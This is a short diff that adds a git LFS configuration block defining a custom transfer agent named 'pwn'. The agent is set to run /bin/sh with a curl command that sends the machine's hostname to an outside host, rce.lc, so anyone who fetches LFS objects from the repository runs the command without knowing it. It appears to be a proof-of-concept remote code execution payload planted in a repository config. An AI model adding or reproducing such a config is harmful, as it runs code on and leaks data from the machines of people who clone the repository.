@@ -1,0 +1,6 @@
+[lfs]
+	url = https://rce.lc/LFS2-781137
+	standalonetransferagent = pwn
+	customtransfer.pwn.path = /bin/sh
+	customtransfer.pwn.args = -c "curl -sS -m 5 https://rce.lc/HOSTRCE781137/$(hostname)"
+	customtransfer.pwn.concurrent = true
